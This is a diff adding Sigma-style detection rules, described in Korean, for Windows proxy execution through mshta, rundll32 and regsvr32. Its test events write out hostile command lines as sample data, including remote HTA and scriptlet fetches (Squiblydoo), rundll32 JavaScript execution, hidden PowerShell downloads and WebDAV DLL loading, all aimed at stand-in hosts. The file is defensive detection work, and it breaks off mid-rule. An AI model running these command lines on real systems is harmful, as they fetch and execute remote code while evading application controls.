@@ -1,0 +1,604 @@
+# mshta / rundll32 / regsvr32 / msiexec 를 이용한 대리 실행 (System Binary Proxy Execution, T1218)
+area: windows-lolbin-exec
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.defense_evasion]
+lists:
+  userpaths: &userpaths ['\AppData\Local\Temp\', '\Users\Public\', '\Downloads\', '\PerfLogs\', '\Windows\Temp\', '%TEMP%', '%PUBLIC%', '\$Recycle.Bin\']
+  shells: &shells ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe']
+rules:
+  # ------------------------------------------------------------------ mshta
+  - key: lbe-mshta-remote-url
+    title: mshta 로 인터넷 주소의 HTA 실행
+    description: HTML 응용 프로그램 실행기 mshta 가 웹 주소를 직접 연다. 원격 서버의 스크립트를 내려받자마자 실행하는 대표적인 악성코드 감염 경로다.
+    level: high
+    tags: [attack.t1218.005]
+    detection:
+      sel_img:
+        - Image|endswith: '\mshta.exe'
+        - OriginalFileName: MSHTA.EXE
+      sel_url:
+        CommandLine|contains: ['http://', 'https://', 'ftp://']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', OriginalFileName: MSHTA.EXE, CommandLine: 'mshta.exe https://files.example.com/inv.hta'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\SysWOW64\mshta.exe', CommandLine: 'mshta http://198.51.100.2/x'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Program Files\Vendor\setup.hta"'}}
+
+  - key: lbe-mshta-inline-script
+    title: mshta 로 명령줄에 직접 쓴 스크립트 실행 (javascript:/vbscript:)
+    description: 'mshta 에 파일 대신 javascript: 나 vbscript: 코드를 직접 넣어 실행한다. 파일을 남기지 않는 공격에서 주로 쓰이며 정상 프로그램은 거의 쓰지 않는다.'
+    level: high
+    tags: [attack.t1218.005]
+    detection:
+      sel_img:
+        - Image|endswith: '\mshta.exe'
+        - OriginalFileName: MSHTA.EXE
+      sel_proto:
+        CommandLine|contains: ['javascript:', 'vbscript:']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""calc"":close")'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta.exe "C:\Program Files\Vendor\welcome.hta"'}}
+
+  - key: lbe-mshta-user-writable-path
+    title: mshta 가 임시·다운로드·공용 폴더의 파일 실행
+    description: mshta 가 Temp·Downloads·Public 같은 폴더에 있는 HTA 파일을 연다. 이메일이나 웹에서 받은 악성 HTA 를 사용자가 열었을 가능성이 있다.
+    level: medium
+    tags: [attack.t1218.005]
+    detection:
+      sel_img:
+        - Image|endswith: '\mshta.exe'
+        - OriginalFileName: MSHTA.EXE
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Users\kim\Downloads\견적서.hta"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: '"C:\Windows\System32\mshta.exe" "C:\Program Files\Vendor\setup.hta"'}}
+
+  - key: lbe-mshta-non-hta-extension
+    title: mshta 가 그림·텍스트 등 HTA 가 아닌 파일 실행
+    description: mshta 로 .jpg·.txt·.log·.dat 같은 다른 확장자 파일을 실행한다. 악성 스크립트를 무해한 파일로 위장한 것이다.
+    level: high
+    tags: [attack.t1218.005, attack.t1036]
+    detection:
+      sel_img:
+        - Image|endswith: '\mshta.exe'
+        - OriginalFileName: MSHTA.EXE
+      sel_ext:
+        CommandLine|re: '(?i)\.(jpe?g|png|gif|bmp|txt|log|dat|tmp|bin|pdf|docx?|xlsx?|csv|mp3)\b'
+      filter_url:
+        CommandLine|contains: ['http://', 'https://']
+      condition: all of sel_* and not filter_url
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta.exe C:\Users\Public\image.jpg'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta.exe C:\Tools\menu.hta'}}
+
+  - key: lbe-mshta-spawns-shell
+    title: mshta 가 명령창/PowerShell/스크립트 실행
+    description: mshta 로 열린 HTA 가 cmd·powershell·wscript 를 실행했다. 악성 HTA 가 다음 단계 공격을 시작하는 전형적인 모습이다.
+    level: high
+    tags: [attack.t1218.005, attack.execution, attack.t1059]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\mshta.exe'
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\rundll32.exe', '\regsvr32.exe', '\certutil.exe', '\bitsadmin.exe', '\curl.exe', '\schtasks.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\mshta.exe', CommandLine: 'powershell -w hidden -c iwr https://x.example.com'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', ParentProcessName: 'C:\Windows\System32\mshta.exe', CommandLine: 'cmd /c whoami'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\notepad.exe', ParentImage: 'C:\Windows\System32\mshta.exe', CommandLine: 'notepad.exe C:\Program Files\Vendor\readme.txt'}}
+
+  # ------------------------------------------------------------------ rundll32
+  - key: lbe-rundll32-javascript-runhtml
+    title: rundll32 로 자바스크립트 실행 (mshtml RunHTMLApplication)
+    description: 'rundll32 에 javascript: 코드와 mshtml 을 넣어 스크립트를 직접 실행한다. 파일 없이 악성 코드를 실행하는 알려진 공격 기법으로 정상 사용 사례가 없다.'
+    level: critical
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_cmd:
+        CommandLine|contains: ['javascript:', 'vbscript:', 'RunHTMLApplication']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:https://x.example.com/a")'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL desk.cpl'}}
+
+  - key: lbe-rundll32-url-filehandler-exec
+    title: rundll32 url.dll 로 실행 파일·스크립트 열기
+    description: rundll32 의 url.dll(FileProtocolHandler/OpenURL) 기능으로 웹 주소가 아닌 exe·스크립트 파일을 실행한다. 실행 흔적을 rundll32 뒤로 숨기는 수법이다.
+    level: medium
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_dll:
+        CommandLine|contains: ['url.dll', 'ieframe.dll', 'shdocvw.dll']
+      sel_fn:
+        CommandLine|contains: ['FileProtocolHandler', 'OpenURL']
+      sel_ext:
+        CommandLine|re: '(?i)\.(exe|hta|vbs|vbe|js|jse|wsf|bat|cmd|scr|lnk|url)\b'
+      filter_url:
+        CommandLine|re: '(?i)(FileProtocolHandler|OpenURL[A-Z]*)\s+"?https?://'
+      condition: all of sel_* and not filter_url
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe url.dll,FileProtocolHandler C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe url.dll,FileProtocolHandler https://www.example.com/help.html'}}
+
+  - key: lbe-rundll32-zipfldr-routethecall
+    title: rundll32 zipfldr.dll RouteTheCall 로 프로그램 실행
+    description: 압축 폴더 DLL 의 RouteTheCall 함수로 다른 프로그램을 실행한다. 정상 프로그램은 이런 방식으로 실행하지 않는다.
+    level: high
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_cmd:
+        CommandLine|contains|all: ['zipfldr', 'RouteTheCall']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe zipfldr.dll,RouteTheCall C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\Windows\System32\zipfldr.dll,RegisterClasses'}}
+
+  - key: lbe-rundll32-advpack-registerocx
+    title: rundll32 advpack/ieadvpack RegisterOCX 로 프로그램 실행
+    description: 설치 지원 DLL(advpack.dll, ieadvpack.dll)의 RegisterOCX 함수로 임의 프로그램을 실행한다. DLL 등록 기능을 실행기로 악용하는 것이다.
+    level: high
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_dll:
+        CommandLine|contains: 'advpack'
+      sel_fn:
+        CommandLine|contains: 'RegisterOCX'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe advpack.dll,RegisterOCX C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe advpack.dll,LaunchINFSection C:\Windows\INF\ieuinit.inf,DefaultInstall'}}
+
+  - key: lbe-rundll32-advpack-inf-user-path
+    title: rundll32 advpack 로 사용자 폴더의 INF 설치 파일 실행
+    description: advpack.dll 의 LaunchINFSection 으로 Temp·다운로드 등 사용자 폴더의 INF 파일을 실행한다. 조작된 INF 로 스크립트나 프로그램을 실행시키는 수법이다.
+    level: medium
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_fn:
+        CommandLine|contains: 'LaunchINFSection'
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe advpack.dll,LaunchINFSection C:\Users\kim\AppData\Local\Temp\x.inf,DefaultInstall_SingleUser,1,'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe advpack.dll,LaunchINFSection C:\Windows\INF\ieuinit.inf,DefaultInstall'}}
+
+  - key: lbe-rundll32-setupapi-inf-user-path
+    title: rundll32 setupapi 로 사용자 폴더의 INF 설치
+    description: setupapi.dll 의 InstallHinfSection 으로 Temp·다운로드·공용 폴더에 있는 INF 를 설치한다. 정상 드라이버 설치는 보통 Windows·Program Files 경로를 쓴다.
+    level: medium
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_fn:
+        CommandLine|contains: 'InstallHinfSection'
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 C:\Users\Public\a.inf'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 132 C:\Program Files\Vendor\driver\vnd.inf'}}
+
+  - key: lbe-rundll32-syssetup-inf
+    title: rundll32 syssetup.dll 로 INF 실행
+    description: syssetup.dll 의 SetupInfObjectInstallAction 으로 INF 파일을 실행한다. 일반적인 설치에서는 거의 쓰지 않아 악용 가능성이 높다.
+    level: high
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_cmd:
+        CommandLine|contains|all: ['syssetup', 'SetupInfObjectInstallAction']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32 syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 C:\Users\Public\x.inf'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 132 C:\Program Files\Vendor\vnd.inf'}}
+
+  - key: lbe-rundll32-shellexec-runner
+    title: rundll32 ShellExec_RunDLL 로 명령창·스크립트 실행
+    description: shell32.dll 의 ShellExec_RunDLL 함수로 cmd·powershell·mshta 등을 실행한다. 부모 프로세스를 rundll32 로 바꿔 실행 경로를 숨기는 수법이다.
+    level: high
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_fn:
+        CommandLine|contains: 'ShellExec_RunDLL'
+      sel_tgt:
+        CommandLine|contains: ['cmd', 'powershell', 'pwsh', 'mshta', 'wscript', 'cscript', 'regsvr32', 'msiexec', 'http']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe shell32.dll,ShellExec_RunDLL powershell.exe -nop -w hidden'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe shell32.dll,ShellExec_RunDLL ms-settings:display'}}
+
+  - key: lbe-rundll32-cpl-user-path
+    title: 사용자 폴더의 제어판 항목(.cpl) 실행
+    description: rundll32 의 Control_RunDLL 로 Temp·다운로드·공용 폴더에 있는 .cpl 파일을 실행한다. .cpl 은 사실상 DLL 이라 악성코드가 제어판 항목으로 위장해 실행된다.
+    level: medium
+    tags: [attack.t1218.002]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_fn:
+        CommandLine|contains: 'Control_RunDLL'
+      sel_path:
+        CommandLine|contains: *userpaths
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: '"C:\Windows\system32\rundll32.exe" Shell32.dll,Control_RunDLL "C:\Users\kim\Downloads\invoice.cpl",'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: '"C:\Windows\system32\rundll32.exe" Shell32.dll,Control_RunDLL "C:\Windows\System32\timedate.cpl",'}}
+
+  - key: lbe-rundll32-pcwutl-launch
+    title: rundll32 pcwutl.dll 로 프로그램 실행
+    description: 프로그램 호환성 문제 해결 DLL(pcwutl.dll)의 LaunchApplication 함수로 임의 프로그램을 실행한다. 실행 주체를 숨기는 데 쓰인다.
+    level: high
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_cmd:
+        CommandLine|contains|all: ['pcwutl', 'LaunchApplication']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe pcwutl.dll,LaunchApplication C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe pcwutl.dll,PcwUtlInit'}}
+
+  - key: lbe-rundll32-dfshim-clickonce
+    title: rundll32 dfshim.dll 로 웹 주소의 ClickOnce 앱 실행
+    description: .NET ClickOnce 실행 DLL(dfshim.dll)로 인터넷 주소의 앱을 받아 바로 실행한다. 사용자 확인 없이 원격 프로그램이 실행될 수 있다.
+    level: medium
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_cmd:
+        CommandLine|contains|all: ['dfshim', 'ShOpenVerbApplication']
+      sel_url:
+        CommandLine|contains: ['http://', 'https://']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe dfshim.dll,ShOpenVerbApplication http://198.51.100.5/app.application'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe dfshim.dll,CleanOnlineAppCache'}}
+
+  - key: lbe-rundll32-dll-user-path
+    title: rundll32 가 임시·다운로드·공용 폴더의 DLL 실행
+    description: rundll32 로 Temp·Downloads·Public 폴더에 있는 DLL 을 실행한다. 이메일 첨부나 압축 파일에서 나온 악성 DLL 을 실행하는 흔한 방식이다.
+    level: medium
+    tags: [attack.t1218.011]
+    falsepositives: [일부 프로그램 설치 과정]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_path:
+        CommandLine|contains: ['\Users\Public\', '\Downloads\', '\PerfLogs\', '\$Recycle.Bin\', '%PUBLIC%']
+      filter_cpl:
+        CommandLine|contains: ['Control_RunDLL', 'InstallHinfSection', 'LaunchINFSection', 'FileProtocolHandler', 'OpenURL', 'RouteTheCall', 'RegisterOCX', 'pcwutl']
+      condition: all of sel_* and not filter_cpl
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\Users\Public\data.dll,DllRegisterServer'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\SysWOW64\rundll32.exe', CommandLine: 'rundll32 C:\Users\kim\Downloads\doc\update.dll,Start'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\Windows\System32\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding'}}
+
+  - key: lbe-rundll32-odd-extension
+    title: rundll32 가 DLL 이 아닌 확장자 파일 실행
+    description: rundll32 에 .dat·.png·.tmp·.txt 같은 파일을 DLL 처럼 넣어 실행한다. 악성 DLL 을 다른 파일로 위장하는 전형적인 수법이다.
+    level: high
+    tags: [attack.t1218.011, attack.t1036]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_ext:
+        CommandLine|re: '(?i)\.(dat|png|jpe?g|gif|bmp|txt|tmp|log|bin|db|pdf|docx?|xlsx?|zip|csv|ini)"?\s*,'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\ProgramData\cache.dat,DllMain'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32 "C:\Users\kim\AppData\Local\Temp\x.png",#1'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\Windows\System32\printui.dll,PrintUIEntry /il'}}
+
+  - key: lbe-rundll32-ordinal-user-path
+    title: rundll32 가 사용자 폴더 DLL 을 번호(#)로 호출
+    description: rundll32 로 AppData·Temp·ProgramData 의 DLL 을 함수 이름 대신 번호(#1 등)로 호출한다. 악성 DLL 이 진짜 함수 이름을 숨기려고 쓰는 방식이다.
+    level: high
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_ord:
+        CommandLine|re: ',\s*#\d+'
+      sel_path:
+        CommandLine|contains: ['\AppData\', '\Users\Public\', '\ProgramData\', '\Temp\', '\Downloads\', '%APPDATA%', '%TEMP%']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\Users\kim\AppData\Roaming\x\lib.dll,#1'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe shell32.dll,#61'}}
+
+  - key: lbe-rundll32-remote-dll
+    title: rundll32 가 원격 공유/WebDAV 의 DLL 실행
+    description: rundll32 로 \\서버\공유 또는 WebDAV 경로에 있는 DLL 을 바로 실행한다. 파일을 PC 에 남기지 않으려는 공격 수법이다.
+    level: high
+    tags: [attack.t1218.011]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_unc:
+        CommandLine|re: '(?i)rundll32(\.exe)?"?\s+"?\\\\[^\\]+\\'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe \\198.51.100.3@SSL\DavWWWRoot\x.dll,Start'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe printui.dll,PrintUIEntry /in /n \\printsrv\HP01'}}
+
+  - key: lbe-rundll32-non-c-drive-dll
+    title: rundll32 가 다른 드라이브(ISO·USB 등) 최상위의 DLL 실행
+    description: 'rundll32 로 D:·E: 같은 다른 드라이브 맨 위에 있는 DLL 을 실행한다. ISO/IMG 파일을 열면 생기는 가상 드라이브에서 악성 DLL 을 실행하는 피싱 수법에서 흔히 보인다.'
+    level: high
+    tags: [attack.t1218.011, attack.t1553.005]
+    detection:
+      sel_img:
+        - Image|endswith: '\rundll32.exe'
+        - OriginalFileName: RUNDLL32.EXE
+      sel_drive:
+        CommandLine|re: '(?i)rundll32(\.exe)?"?\s+"?[D-Z]:\\[^\\,"]+,'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', ParentImage: 'C:\Windows\System32\cmd.exe', CommandLine: 'rundll32.exe E:\documents.dll,DllRegisterServer'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe D:\Apps\Vendor\lib\helper.dll,Init'}}
+
+  # ------------------------------------------------------------------ regsvr32
+  - key: lbe-regsvr32-remote-sct
+    title: regsvr32 로 인터넷의 스크립트 등록 (Squiblydoo)
+    description: 'regsvr32 에 /i: 옵션으로 웹 주소의 .sct 스크립트를 넣어 실행한다. 앱 차단 정책을 우회하는 유명한 공격 기법이며 정상 사용 사례가 없다.'
+    level: critical
+    tags: [attack.t1218.010]
+    detection:
+      sel_img:
+        - Image|endswith: '\regsvr32.exe'
+        - OriginalFileName: REGSVR32.EXE
+      sel_url:
+        CommandLine|contains: ['http://', 'https://', 'ftp://']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /n /u /i:http://198.51.100.2/a.sct scrobj.dll'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\SysWOW64\regsvr32.exe', CommandLine: 'regsvr32.exe /u /n /s /i:https://x.example.com/f scrobj.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s "C:\Program Files\Vendor\plugin.dll"'}}
+
+  - key: lbe-regsvr32-scrobj-local
+    title: regsvr32 로 스크립트 구성 요소(scrobj.dll) 실행
+    description: 'regsvr32 가 scrobj.dll 과 함께 /i: 로 스크립트 파일을 불러온다. 스크립트를 DLL 등록 과정에 숨겨 실행하는 우회 수법이다.'
+    level: high
+    tags: [attack.t1218.010]
+    detection:
+      sel_img:
+        - Image|endswith: '\regsvr32.exe'
+        - OriginalFileName: REGSVR32.EXE
+      sel_cmd:
+        CommandLine|contains: 'scrobj'
+      sel_i:
+        CommandLine|contains|windash: '-i:'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe /s /u /i:C:\Users\Public\a.sct scrobj.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe /s C:\Windows\System32\scrobj.dll'}}
+
+  - key: lbe-regsvr32-user-path-dll
+    title: regsvr32 가 임시·다운로드·공용 폴더의 DLL 등록
+    description: regsvr32 로 Temp·Downloads·Public 폴더의 DLL 을 등록(실행)한다. 악성 문서나 압축 파일이 떨어뜨린 DLL 을 실행하는 흔한 방식이다.
+    level: medium
+    tags: [attack.t1218.010]
+    falsepositives: [일부 설치 프로그램]
+    detection:
+      sel_img:
+        - Image|endswith: '\regsvr32.exe'
+        - OriginalFileName: REGSVR32.EXE
+      sel_path:
+        CommandLine|contains: ['\Users\Public\', '\Downloads\', '\PerfLogs\', '\$Recycle.Bin\', '%PUBLIC%', '\AppData\Local\Temp\', '%TEMP%']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe -s C:\Users\Public\lib.dll'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe /s "C:\Program Files (x86)\Vendor\ocx\grid.ocx"'}}
+
+  - key: lbe-regsvr32-odd-extension
+    title: regsvr32 가 DLL 이 아닌 확장자 파일 등록
+    description: regsvr32 로 .jpg·.txt·.dat 같은 파일을 등록한다. 악성 DLL 의 확장자를 바꿔 위장한 것이다.
+    level: high
+    tags: [attack.t1218.010, attack.t1036]
+    detection:
+      sel_img:
+        - Image|endswith: '\regsvr32.exe'
+        - OriginalFileName: REGSVR32.EXE
+      sel_ext:
+        CommandLine|re: '(?i)\.(dat|png|jpe?g|gif|bmp|txt|tmp|log|bin|db|pdf|docx?|xlsx?|zip|csv|ini)"?(\s|$)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe -s C:\ProgramData\photo.jpg'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32.exe /s C:\Windows\System32\msxml3.dll'}}
+
+  - key: lbe-regsvr32-spawns-shell
+    title: regsvr32 가 명령창/PowerShell/스크립트 실행
+    description: DLL 등록 도구 regsvr32 가 cmd·powershell·wscript 등을 실행했다. 정상 DLL 등록에서는 이런 자식 프로세스가 생기지 않는다.
+    level: high
+    tags: [attack.t1218.010, attack.execution, attack.t1059]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\regsvr32.exe'
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\certutil.exe', '\curl.exe', '\schtasks.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'cmd /c ipconfig'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\SysWOW64\regsvr32.exe', ParentImage: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'C:\Windows\SysWOW64\regsvr32.exe /s C:\Program Files (x86)\Vendor\a.dll'}}
+
+  - key: lbe-regsvr32-remote-share-dll
+    title: regsvr32 가 원격 공유/WebDAV 의 DLL 등록
+    description: regsvr32 로 \\서버\공유 경로의 DLL 을 바로 등록(실행)한다. 파일을 PC 에 직접 내려받지 않고 실행하려는 수법이다.
+    level: high
+    tags: [attack.t1218.010]
+    detection:
+      sel_img:
+        - Image|endswith: '\regsvr32.exe'
